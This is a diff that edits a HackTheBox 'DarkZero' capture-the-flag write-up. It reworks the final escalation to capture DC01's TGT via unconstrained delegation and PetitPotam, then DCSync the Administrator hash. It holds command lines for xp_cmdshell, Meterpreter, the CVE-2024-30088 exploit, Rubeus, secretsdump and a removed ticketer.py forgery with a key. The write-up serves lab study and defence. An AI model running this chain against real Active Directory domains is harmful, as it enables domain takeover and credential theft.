@@ -1,13 +1,13 @@
 ---
 title: "DarkZero"
 date: 2025-10-05
-tags: [windows, active-directory, mssql, kerberos, CVE-2024-30088, golden-ticket, rubeus, privesc]
+tags: [windows, active-directory, mssql, kerberos, CVE-2024-30088, unconstrained-delegation, dcsync, rubeus, privesc]
 difficulty: hard
 platform: HTB
-description: "Active Directory box featuring MSSQL lateral movement across two domains, kernel exploitation (CVE-2024-30088) via Metasploit, and Golden Ticket via Rubeus + PetitPotam to compromise the forest."
+description: "Active Directory box featuring MSSQL lateral movement across two domains, kernel exploitation (CVE-2024-30088) via Metasploit, and a captured DC01 ticket via Rubeus + PetitPotam to DCSync the second domain."
 featured: true
 scene: void
-chain: ["MSSQL", "Cross-domain link", "CVE-2024-30088", "Golden Ticket", "Forest"]
+chain: ["MSSQL", "Cross-domain link", "CVE-2024-30088", "DC01 TGT", "DCSync"]
 ---
 
 ## Overview
@@ -26,11 +26,11 @@ chain: ["MSSQL", "Cross-domain link", "CVE-2024-30088", "Golden Ticket", "Forest
 - MSSQL server access → linked server pivot to DC02 via `use_link`
 - Enable `xp_cmdshell` → upload Meterpreter shell as `svc_sql`
 - winPEAS flags CVE-2024-30088 → Metasploit exploit → `NT AUTHORITY\SYSTEM` → `user.txt`
-- Rubeus + PetitPotam → catch DC01 TGT → secretsdump krbtgt AES key → Golden Ticket as DC01$ → dump Administrator hash → `evil-winrm` → `root.txt`
+- Rubeus + PetitPotam → catch DC01's TGT → DCSync the Administrator hash with secretsdump → `evil-winrm` → `root.txt`
 
 ## Tools Used
 
-- nmap, crackmapexec, bloodhound-python, BloodHound, neo4j, impacket-mssqlclient, msfvenom, msfconsole, winPEAS, Rubeus, PetitPotam, impacket-secretsdump, impacket-ticketer, evil-winrm
+- nmap, crackmapexec, bloodhound-python, BloodHound, neo4j, impacket-mssqlclient, msfvenom, msfconsole, winPEAS, Rubeus, PetitPotam, impacket-secretsdump, impacket-ticketConverter, evil-winrm
 
 ## Setup / Notes
 
@@ -236,7 +236,7 @@ winPEASx64.exe
 
 ![winPEAS running](/images/writeups/darkzero/19.png)
 
-winPEAS uses a color legend: focus on red:
+winPEAS uses a colour legend: focus on red:
 
 ![winPEAS legend](/images/writeups/darkzero/20.png)
 
@@ -270,11 +270,13 @@ Now `whoami` returns `nt authority\system`. Navigate to Administrator's desktop:
 
 ---
 
-## Post-Exploitation: Golden Ticket
+## Post-Exploitation: TGT Capture to DCSync
 
 With SYSTEM on DC02, the next goal is compromising `darkzero.htb` (DC01) to get `root.txt`.
 
 ### Catch DC01 TGT with Rubeus
+
+DC02 is a domain controller, and domain controllers are trusted for unconstrained delegation by default. When another machine authenticates to a host like that and its ticket may be delegated, it sends a copy of its TGT along, and that copy stays in memory. We're SYSTEM on DC02, so we can read it. All that's left is making DC01 log in to us.
 
 Upload Rubeus and monitor for TGTs:
 
@@ -309,36 +311,17 @@ impacket-ticketConverter dc01.kirbi dc01.ccache
 export KRB5CCNAME=dc01.ccache
 ```
 
-### Dump krbtgt AES Key
+### DCSync the Administrator Hash
+
+The ticket belongs to `DC01$`, the computer account of a domain controller. Domain controllers replicate password data between each other, so this account may simply ask for it. That's DCSync, and `secretsdump.py` does it with the ticket we just exported:
 
 ```bash
-secretsdump.py -k -no-pass -dc-ip <ip> -just-dc-user DC01$ @darkzero.htb
-```
-
-![secretsdump output: krbtgt AES key](/images/writeups/darkzero/26.png)
-
-### Forge Golden Ticket as DC01$
-
-```bash
-ticketer.py \
-  -aesKey 25e1e7b4219c9b414726983f0f50bbf28daa11dd4a24eed82c451c4d763c9941 \
-  -domain-sid S-1-5-21-1152179935-589108180-1989892463 \
-  -domain DARKZERO.HTB \
-  -user-id 1000 DC01$
-```
-
-> The `aesKey` signs the forged TGT. The `domain-sid` + `user-id` place it in the right domain context. `DC01$` is the machine account we're impersonating.
-
-![Golden Ticket (DC01$.ccache) generated](/images/writeups/darkzero/27.png)
-
-### Dump Administrator Hash
-
-```bash
-export KRB5CCNAME=DC01$.ccache
 secretsdump.py -k -no-pass -dc-ip <ip> -just-dc-user Administrator @darkzero.htb
 ```
 
 ![Administrator NTLM hash extracted](/images/writeups/darkzero/28.png)
+
+> When I did this box, I took a detour here: I dumped the keys of `DC01$` and forged a ticket with them using `ticketer.py`. That isn't a Golden Ticket, because a Golden Ticket is signed with the key of `krbtgt`. It wasn't needed either, since the captured TGT already gives DCSync rights.
 
 ### Root via evil-winrm
 
@@ -355,7 +338,7 @@ evil-winrm -i <ip> -u Administrator -H <NTLM_hash>
 - Always enumerate for multi-domain environments, linked MSSQL servers can be a direct bridge between domains
 - `xp_cmdshell` via `sysadmin` SQL auth gives immediate code execution; restrict SQL server privileges in production
 - CVE-2024-30088 shows kernel vulnerabilities remain a reliable SYSTEM path, keep servers patched
-- PetitPotam coerces DC authentication, Golden Ticket attacks persist indefinitely once you have the krbtgt key
+- SYSTEM on a host with unconstrained delegation means you can capture the TGT of any machine you can coerce into logging in. If that machine is a DC, one ticket is enough for DCSync
 - Time sync (`ntpdate`) is non-negotiable for Kerberos, anything over 5 minutes skew kills the auth
 
 ## References
